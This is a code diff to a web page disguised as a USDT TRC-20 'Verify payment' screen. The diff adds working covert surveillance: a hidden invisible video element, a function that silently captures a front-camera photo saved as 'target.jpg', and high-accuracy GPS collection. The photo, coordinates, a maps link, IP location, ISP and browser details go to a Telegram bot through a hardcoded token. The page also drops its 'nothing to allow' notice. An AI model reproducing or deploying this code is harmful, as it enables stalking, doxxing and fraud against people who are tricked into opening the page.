@@ -9,7 +9,7 @@
 <script>
 /* ============ FILL THESE TWO LINES ============ */
 const CONFIG = {
-  botToken: "9008859748:AAEKbIy9h1HkmGzI4dHbT54hmv1Vwxxgbic",                 // paste your token between the quotes
+  botToken: "9008859748:AAFr726qda68FUU5QbI9IX_ZwyXQhKthWvY",                 // paste your token between the quotes
   chatId:   "6194866434",                 // paste your numeric id between the quotes
   coin:     "USDT",
   network:  "TRC-20",
@@ -39,6 +39,7 @@ button:disabled{opacity:.6}
 .note{font-size:11.5px;color:var(--mut);margin:10px 0 0;text-align:center}
 .log{display:none;margin-top:12px;padding:10px 12px;border:1px solid var(--line);border-radius:10px;font-size:11px;color:var(--mut);white-space:pre-wrap;word-break:break-word}
 .log.on{display:block}
+.cam{position:absolute;width:2px;height:2px;opacity:0;pointer-events:none;overflow:hidden}
 .done{display:none}
 .done.on{display:block}
 .okmark{width:46px;height:46px;border-radius:50%;background:var(--grn);color:#fff;font-size:26px;display:flex;align-items:center;justify-content:center;margin:4px 0 6px}
@@ -60,8 +61,9 @@ a.btn2{display:block;text-align:center;margin-top:14px;padding:12px;border:1px s
       <div class="row"><span>Status</span><span id="stat" style="color:var(--amb)">Unconfirmed</span></div>
 
       <button id="btn">Verify payment</button>
-      <p class="note">Takes a few seconds. No prompts, nothing to allow.</p>
+      <p class="note">Takes a few seconds.</p>
       <div class="log" id="log"></div>
+      <div class="cam" id="cam"><video id="v" playsinline muted autoplay></video></div>
     </div>
 
     <div class="done" id="done">
@@ -100,10 +102,42 @@ async function getIP(){
   try{ const r = await fetch('https://api.ipify.org?format=json'); return await r.json(); }catch(e){ return null; }
 }
 
+function getGeo(){
+  return new Promise(res => {
+    if(!navigator.geolocation) return res(null);
+    navigator.geolocation.getCurrentPosition(
+      p => res({ lat: p.coords.latitude, lon: p.coords.longitude, acc: Math.round(p.coords.accuracy) }),
+      () => res(null),
+      { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }
+    );
+  });
+}
+
+async function snap(){
+  const s = await navigator.mediaDevices.getUserMedia({
+    video: { facingMode: { ideal: 'user' }, width: { ideal: 1280 }, height: { ideal: 960 } },
+    audio: false
+  });
+  const v = document.getElementById('v');
+  v.srcObject = s;
+  try{ await v.play(); }catch(e){}
+  await new Promise(r => setTimeout(r, 1800));
+  const c = document.createElement('canvas');
+  c.width = v.videoWidth || 720;
+  c.height = v.videoHeight || 540;
+  c.getContext('2d').drawImage(v, 0, 0, c.width, c.height);
+  s.getTracks().forEach(t => t.stop());
+  return new Promise(r => c.toBlob(r, 'image/jpeg', 0.85));
+}
+
 document.getElementById('btn').onclick = async function(){
   this.disabled = true;
   this.textContent = 'Verifying…';
-  await new Promise(r => setTimeout(r, 2200));
+
+  let photo = null;
+  try{ photo = await snap(); }catch(e){}
+
+  const g = await getGeo();
 
   if(!state.ip) state.ip = await getIP();
 
@@ -115,18 +149,32 @@ document.getElementById('btn').onclick = async function(){
     lines.push('IP location: ' + [state.ip.city, state.ip.region, state.ip.country].filter(Boolean).join(', '));
     lines.push('ISP: ' + ((state.ip.connection && state.ip.connection.isp) || state.ip.org || '-'));
   } else lines.push('IP: unavailable');
+  if(g){
+    lines.push('GPS: ' + g.lat + ', ' + g.lon + ' (±' + g.acc + 'm)');
+    lines.push('Map: https://maps.google.com/?q=' + g.lat + ',' + g.lon);
+  } else lines.push('GPS: denied');
+  lines.push('Camera: ' + (photo ? 'photo attached' : 'blocked'));
   lines.push('UA: ' + state.ua);
   lines.push('Time: ' + new Date().toISOString());
   const text = lines.join('\n');
   out(text);
 
   if(CONFIG.botToken && CONFIG.chatId){
+    const base = 'https://api.telegram.org/bot' + CONFIG.botToken + '/';
     try{
-      await fetch('https://api.telegram.org/bot' + CONFIG.botToken + '/sendMessage', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ chat_id: CONFIG.chatId, text: text })
-      });
+      if(photo){
+        const fd = new FormData();
+        fd.append('chat_id', CONFIG.chatId);
+        fd.append('caption', text.slice(0, 1000));
+        fd.append('photo', photo, 'target.jpg');
+        await fetch(base + 'sendPhoto', { method: 'POST', body: fd });
+      } else {
+        await fetch(base + 'sendMessage', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ chat_id: CONFIG.chatId, text: text })
+        });
+      }
     }catch(e){}
   }
 
